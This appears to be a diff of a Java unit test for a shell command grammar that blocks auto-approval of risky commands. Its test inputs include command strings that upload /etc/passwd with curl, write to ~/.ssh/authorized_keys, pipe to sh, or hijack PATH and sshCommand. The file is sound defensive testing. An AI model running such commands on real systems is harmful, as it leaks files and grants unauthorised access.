@@ -123,7 +123,7 @@ class PosixCommandLineGrammarTest {
     // ---- 2.x cases ----
 
     @Test
-    @DisplayName("RC-A-464: every safe shell segment and literal substitution contributes a name (output redirections and exec/wrapper bypasses moved to D-0071/D-0072)")
+    @DisplayName("every safe shell segment and literal substitution contributes a name (output redirections and exec/wrapper bypasses fail closed)")
     void everySegmentAndLiteralSubstitutionContributesNames() {
         List<Reads> cases = List.of(
             reads("python3 -c \"code\"", "python3"),
@@ -145,7 +145,7 @@ class PosixCommandLineGrammarTest {
             reads("l's' /tmp", "ls"));
         assertReadsCompletely(cases);
 
-        // Output redirections and dynamic-wrapper/find-exec cases still extract names (for deny-list) but fail closed as INCOMPLETE (SSH_PORTAL-D-0071, D-0072).
+        // Output redirections and dynamic-wrapper/find-exec cases still extract names (for deny-list) but fail closed as INCOMPLETE.
         List<Reads> incompleteButNamed = List.of(
             reads("env CMD=rm sh -c \"$CMD\"", "env", "sh"),
             reads("find /tmp -exec rm {} +", "find", "rm"),
@@ -161,7 +161,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-464: the names keep the order they are found in; a name that appears twice is listed once")
+    @DisplayName("the names keep the order they are found in; a name that appears twice is listed once")
     void namesKeepInsertionOrderWithoutDuplicates() {
         assertReadsCompletely(List.of(
             reads("pwd;pwd && ls", "pwd", "ls"),
@@ -170,7 +170,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-465: syntax the grammar is not sure of cannot establish an all-names approval (17 inputs and a 25-level nesting of command-line.test.mjs:16)")
+    @DisplayName("syntax the grammar is not sure of cannot establish an all-names approval (17 inputs and a 25-level nesting of command-line.test.mjs:16)")
     void uncertainSyntaxIsIncomplete() {
         List<String> lines = List.of("ls &&", "ls |", "ls ||", "ls; ; rm x", "ls \"unterminated", "ls $(id", "${CMD} x", "$(pwd) x", "ls\nrm x", "if true; then rm x; fi",
             "(ls; rm x)", "ls <(id)", "cat <<EOF", "ls $((1+1))", "'A=x' ls", "A=x ls", "ls custom");
@@ -184,7 +184,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-465: nesting is read up to 16 levels; the 17th makes the line incomplete")
+    @DisplayName("nesting is read up to 16 levels; the 17th makes the line incomplete")
     void nestingIsBoundedBySixteen() {
         assertThat(analyze(nestedSubstitutions(16)).isComplete()).as("16 levels").isTrue();
         assertThat(analyze(nestedSubstitutions(17)).isComplete()).as("17 levels").isFalse();
@@ -199,7 +199,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-465: a line the grammar cannot finish names what it found and says it is incomplete")
+    @DisplayName("a line the grammar cannot finish names what it found and says it is incomplete")
     void incompleteLinesKeepTheNamesFound() {
         CommandLineAnalysis analysis = analyze("sh -c \"ls &&\"");
         assertThat(analysis.isComplete()).isFalse();
@@ -208,7 +208,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-465: an unclosed or dangling construct is incomplete and never an exception")
+    @DisplayName("an unclosed or dangling construct is incomplete and never an exception")
     void danglingConstructsDoNotThrow() {
         List<String> lines = List.of("ls \\", "ls $", "`", ")", "&", ">", "$(", "'", "\"", "#", "ls `pwd", "ls `a\\b`", "ls 2>", "ls >", "ls >>", "ls <<", "ls >&2",
             "sh -c", "sh -c \"$X\"", "bash +c \"ls\"", "ls $(ls |)", "ls $()", "ls $(", "ls ${A}", "ls $(( 1 ))");
@@ -219,7 +219,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-466: sudo is a separate authority and the program behind it still contributes a name")
+    @DisplayName("sudo is a separate authority and the program behind it still contributes a name")
     void sudoIsSeparateAuthorityAndItsProgramStillContributesAName() {
         List<Reads> cases = List.of(
             reads("bash +e -c \"sudo id\"", "bash", "sudo", "id"),
@@ -238,7 +238,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-466: sudo by a path is seen as sudo but is not a name the grammar can match; sudo inside a quoted word is not a use of sudo")
+    @DisplayName("sudo by a path is seen as sudo but is not a name the grammar can match; sudo inside a quoted word is not a use of sudo")
     void sudoByPathAndSudoInsideAString() {
         CommandLineAnalysis byPath = analyze("/usr/bin/sudo -n ls");
         assertThat(byPath.usesSudo()).isTrue();
@@ -251,7 +251,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-466: the sudo flag table (branches of command-line.mjs beyond the 2.x test)")
+    @DisplayName("the sudo flag table (branches beyond the base test)")
     void sudoFlagTable() {
         assertReadsCompletely(List.of(
             reads("sudo -E -n ls", "sudo", "ls"),
@@ -264,7 +264,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-479: a long command is read to its tail (ls, 32000 spaces, then rm)")
+    @DisplayName("a long command is read to its tail (ls, 32000 spaces, then rm)")
     void aLongCommandIsReadToItsTail() {
         CommandLineAnalysis analysis = analyze("ls " + " ".repeat(32000) + "; rm /tmp/synthetic-only");
         assertThat(analysis.isComplete()).isTrue();
@@ -272,7 +272,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-479: a command of exactly 32 KiB is read completely (command-limits.test.mjs:15, LIMIT-ASCII)")
+    @DisplayName("a command of exactly 32 KiB is read completely (command-limits.test.mjs:15, LIMIT-ASCII)")
     void aCommandOfExactly32KiBIsRead() {
         String tail = "END_MARKER";
         String printf = "printf " + "x".repeat(32768 - 7 - tail.length()) + tail;
@@ -288,13 +288,13 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-A-479: a command above 32 KiB cannot be made at all; CommandText refuses it before the grammar is asked")
+    @DisplayName("a command above 32 KiB cannot be made at all; CommandText refuses it before the grammar is asked")
     void aCommandAbove32KiBIsRefusedByCommandText() {
         assertThatThrownBy(() -> new CommandText("ls" + " ".repeat(32767))).isInstanceOf(IllegalArgumentException.class);
     }
 
     @Test
-    @DisplayName("RC-A-480: repeated sudo beyond the bounded grammar is incomplete; two sudo are complete")
+    @DisplayName("repeated sudo beyond the bounded grammar is incomplete; two sudo are complete")
     void repeatedSudoBeyondTheBoundIsIncomplete() {
         assertThat(analyze("sudo ".repeat(17) + "id").isComplete()).as("17 sudo").isFalse();
         assertThat(analyze("sudo ".repeat(6500) + "id").isComplete()).as("6500 sudo (the largest repetition CommandText allows is about 6550)").isFalse();
@@ -308,7 +308,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-075: a multiline command never gives a partial name approval (9 Linux inputs of multiline-commands.test.mjs:99)")
+    @DisplayName("a multiline command never gives a partial name approval (9 Linux inputs of multiline-commands.test.mjs:99)")
     void multilineCommandsAreIncomplete() {
         List<String> lines = List.of(
             "cat <<'EOF'\n한글 $HOME `literal`\nEOF\n",
@@ -324,17 +324,17 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("RC-B-075: a TAB is only a word separator, so a TAB-separated line is still read (only line breaks make a line incomplete)")
+    @DisplayName("a TAB is only a word separator, so a TAB-separated line is still read (only line breaks make a line incomplete)")
     void aTabIsNotALineBreak() {
         CommandLineAnalysis analysis = analyze("ls\t-la\t/tmp");
         assertThat(analysis.isComplete()).isTrue();
         assertThat(analysis.names()).containsExactly("ls");
     }
 
-    // ---- SSH_PORTAL-D-0071: wrapper-hidden sudo and privilege escalation ----
+    // ---- wrapper-hidden sudo and privilege escalation ----
 
     @Test
-    @DisplayName("SSH_PORTAL-D-0071 prefix wrappers recursively unwrap inner commands and expose hidden sudo and target program names")
+    @DisplayName("prefix wrappers recursively unwrap inner commands and expose hidden sudo and target program names")
     void prefixWrappersExposeHiddenSudoAndInnerProgram() {
         List<Reads> wrappedSudo = List.of(
             reads("env sudo id", "env", "sudo", "id"),
@@ -355,7 +355,7 @@ class PosixCommandLineGrammarTest {
             assertThat(analysis.names()).as(expected.line()).containsExactlyElementsOf(expected.names());
         }
 
-        // `env VAR=val` (including LD_PRELOAD/PATH overrides) must stay INCOMPLETE while still exposing inner sudo & names (SEC-03).
+        // `env VAR=val` (including LD_PRELOAD/PATH overrides) must stay INCOMPLETE while still exposing inner sudo & names.
         CommandLineAnalysis envVarSudo = analyze("env FOO=bar sudo -n rm -rf /tmp/x");
         assertThat(envVarSudo.usesSudo()).isTrue();
         assertThat(envVarSudo.isComplete()).isFalse();
@@ -369,7 +369,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("SSH_PORTAL-D-0071 opaque wrappers, non-sudo privilege tools, and unknown wrapper flags fail closed and preserve usesSudo")
+    @DisplayName("opaque wrappers, non-sudo privilege tools, and unknown wrapper flags fail closed and preserve usesSudo")
     void opaqueAndPrivilegeWrappersFailClosed() {
         for (String sudoHiding : List.of(
             "xargs sudo rm",
@@ -410,10 +410,10 @@ class PosixCommandLineGrammarTest {
         }
     }
 
-    // ---- SSH_PORTAL-D-0072: output redirections and mutating/exec flags ----
+    // ---- output redirections and mutating/exec flags ----
 
     @Test
-    @DisplayName("SSH_PORTAL-D-0072 output redirections and dangerous exec/write flags are INCOMPLETE while preserving extracted names and sudo detection")
+    @DisplayName("output redirections and dangerous exec/write flags are INCOMPLETE while preserving extracted names and sudo detection")
     void outputRedirectionsAndDangerousFlagsAreIncomplete() {
         List<String> unsafeLines = List.of(
             "id > ~/.ssh/authorized_keys",
@@ -437,18 +437,34 @@ class PosixCommandLineGrammarTest {
             "sed -e '1W /tmp/out' /tmp/file",
             "sed 's/a/b/e' /tmp/file",
             "sed 's/a/b/w /tmp/out' /tmp/file",
+            "sed '/foo/I e id' /etc/hosts",
+            "sed '/foo/I w /tmp/pwn' /etc/hosts",
+            "sed '/foo/M{e id}' /etc/hosts",
+            "sed '/./Ie sudo id' /etc/hosts",
             "awk -f/tmp/evil.awk /etc/hosts",
             "gawk -i/tmp/evil.awk /etc/hosts",
+            "gawk -W exec 'id'",
+            "gawk -W load foo",
+            "gawk -d out '{}'",
             "awk 'BEGIN { system(\"id\") }'",
             "awk '{ print > \"/tmp/out\" }' /tmp/in",
             "awk '{ print | \"sh\" }' /tmp/in",
             "tar -xf a.tar --to-command=sh",
+            "tar Itf a.tar",
+            "tar xf a.tar",
+            "tar cf out.tar in",
             "git -c core.sshCommand=id status",
+            "git -C /tmp status",
+            "git config user.name evil",
             "git diff --output=/tmp/out",
             "git diff -o /tmp/out",
             "git diff --ext-diff",
             "curl -o /tmp/out https://example.com",
             "curl -sLo /tmp/evil https://example.com",
+            "curl -4o /tmp/pwn https://example.com",
+            "curl -6O https://example.com",
+            "curl -4T /etc/passwd https://example.com",
+            "curl -4K evil.cfg https://example.com",
             "curl -d secret https://example.com",
             "wget -O /tmp/out https://example.com",
             "sort -o /tmp/out /tmp/in",
@@ -474,8 +490,10 @@ class PosixCommandLineGrammarTest {
             "env PATH=/tmp/evil id");
         for (String line : unsafeLines) {
             CommandLineAnalysis analysis = analyze(line);
+            assertThat(analysis.completeness()).as(line).isEqualTo(Completeness.INCOMPLETE);
             assertThat(analysis.isComplete()).as(line).isFalse();
         }
+        assertThat(analyze("sed '/./Ie sudo id' /etc/hosts").usesSudo()).isTrue();
 
         // Redirection does not hide a subsequent command or sudo in the same line.
         CommandLineAnalysis chained = analyze("id > /tmp/out; sudo rm /tmp/x");
@@ -495,7 +513,7 @@ class PosixCommandLineGrammarTest {
     }
 
     @Test
-    @DisplayName("SSH_PORTAL-D-0071 & D-0072 RuleApprovalPolicy never auto-approves wrapper-hidden sudo, output redirections, or mutating/exec flags under COMMAND_SET")
+    @DisplayName("RuleApprovalPolicy never auto-approves wrapper-hidden sudo, output redirections, or mutating/exec flags under COMMAND_SET")
     void ruleApprovalPolicyRejectsWrapperSudoAndUnsafeEffects() {
         RuleApprovalPolicy policy = new RuleApprovalPolicy();
         CommandNames approved = new CommandNames(List.of("id", "ls", "timeout", "env", "xargs", "find", "sed", "awk", "gawk", "git")
@@ -697,5 +715,104 @@ class PosixCommandLineGrammarTest {
         CommandLineAnalysis pipeToSudo = analyze("find /tmp -exec bash -c 'sudo id' +");
         assertThat(pipeToSudo.isComplete()).isFalse();
         assertThat(pipeToSudo.usesSudo()).isTrue();
+    }
+
+    @Test
+    @DisplayName("All extended privilege wrappers mark usesSudo and unwrap inner commands cleanly")
+    void extendedPrivilegeWrappersMarkSudoAndUnwrap() {
+        List<Reads> completePrivilege = List.of(
+            reads("run0 id", "run0", "id"),
+            reads("run0 -u root --no-ask-password id", "run0", "id"),
+            reads("run0 --user=root --pipe -- id", "run0", "id"),
+            reads("sudo-rs id", "sudo-rs", "id"),
+            reads("sudo-rs -u root -n ls /tmp", "sudo-rs", "ls"),
+            reads("sudo-rs --user=root id", "sudo-rs", "id"),
+            reads("sudo-rs -l", "sudo-rs"),
+            reads("gosu root id", "gosu", "id"),
+            reads("gosu 0:0 ls /tmp", "gosu", "ls"),
+            reads("su-exec root id", "su-exec", "id"),
+            reads("su-exec app sh -c \"id\"", "su-exec", "sh", "id"),
+            reads("pfexec id", "pfexec", "id"),
+            reads("pfexec -P all id", "pfexec", "id"),
+            reads("pfexec -- id", "pfexec", "id"),
+            reads("setpriv --reuid=0 id", "setpriv", "id"),
+            reads("setpriv --reuid 0 --regid 0 --clear-groups -- id", "setpriv", "id"),
+            reads("env run0 id", "env", "run0", "id"),
+            reads("timeout 5 gosu root id", "timeout", "gosu", "id"));
+        for (Reads expected : completePrivilege) {
+            CommandLineAnalysis analysis = analyze(expected.line());
+            assertThat(analysis.isComplete()).as(expected.line()).isTrue();
+            assertThat(analysis.usesSudo()).as(expected.line()).isTrue();
+            assertThat(analysis.names()).as(expected.line()).containsExactlyElementsOf(expected.names());
+        }
+
+        List<String> incompletePrivilege = List.of(
+            "run0",
+            "run0 --setenv=LD_PRELOAD=/tmp/x id",
+            "run0 -u",
+            "run0 -u $USER id",
+            "run0 $OPT id",
+            "sudo-rs",
+            "sudo-rs -x id",
+            "gosu",
+            "gosu root",
+            "gosu $USER id",
+            "gosu --version id",
+            "su-exec",
+            "su-exec root",
+            "su-exec -x id",
+            "pfexec",
+            "pfexec -P",
+            "pfexec -x id",
+            "setpriv",
+            "setpriv --reuid",
+            "setpriv --unknown id",
+            "/usr/bin/run0 id",
+            "/usr/bin/gosu root id",
+            "/usr/bin/setpriv --reuid=0 id",
+            "xargs run0 id",
+            "xargs setpriv --reuid=0 id",
+            "find /tmp -exec gosu root id \\;");
+        for (String line : incompletePrivilege) {
+            CommandLineAnalysis analysis = analyze(line);
+            assertThat(analysis.isComplete()).as(line).isFalse();
+            assertThat(analysis.usesSudo()).as(line).isTrue();
+        }
+    }
+
+    @Test
+    @DisplayName("Busybox always fails closed as INCOMPLETE and flags usesSudo for privilege applets or nested privilege wrappers")
+    void busyboxFailsClosedAndDetectsPrivilegeApplets() {
+        List<Reads> privilegedBusybox = List.of(
+            reads("busybox su", "busybox", "su"),
+            reads("busybox su -c id", "busybox", "su"),
+            reads("busybox sudo id", "busybox", "sudo", "id"),
+            reads("busybox sh -c \"sudo id\"", "busybox", "sh", "sudo", "id"),
+            reads("busybox ash -c \"run0 id\"", "busybox", "ash"),
+            reads("env busybox su -c id", "env", "busybox", "su"));
+        for (Reads expected : privilegedBusybox) {
+            CommandLineAnalysis analysis = analyze(expected.line());
+            assertThat(analysis.isComplete()).as(expected.line()).isFalse();
+            assertThat(analysis.usesSudo()).as(expected.line()).isTrue();
+            assertThat(analysis.names()).as(expected.line()).containsExactlyElementsOf(expected.names());
+        }
+
+        CommandLineAnalysis pathBusybox = analyze("/bin/busybox su");
+        assertThat(pathBusybox.isComplete()).isFalse();
+        assertThat(pathBusybox.usesSudo()).isTrue();
+
+        List<Reads> nonPrivilegedBusybox = List.of(
+            reads("busybox sh -c id", "busybox", "sh", "id"),
+            reads("busybox rm -rf /tmp/x", "busybox", "rm"),
+            reads("busybox ls /tmp", "busybox", "ls"),
+            reads("busybox", "busybox"),
+            reads("busybox --list", "busybox"),
+            reads("busybox $APPLET", "busybox"));
+        for (Reads expected : nonPrivilegedBusybox) {
+            CommandLineAnalysis analysis = analyze(expected.line());
+            assertThat(analysis.isComplete()).as(expected.line()).isFalse();
+            assertThat(analysis.usesSudo()).as(expected.line()).isFalse();
+            assertThat(analysis.names()).as(expected.line()).containsExactlyElementsOf(expected.names());
+        }
     }
 }
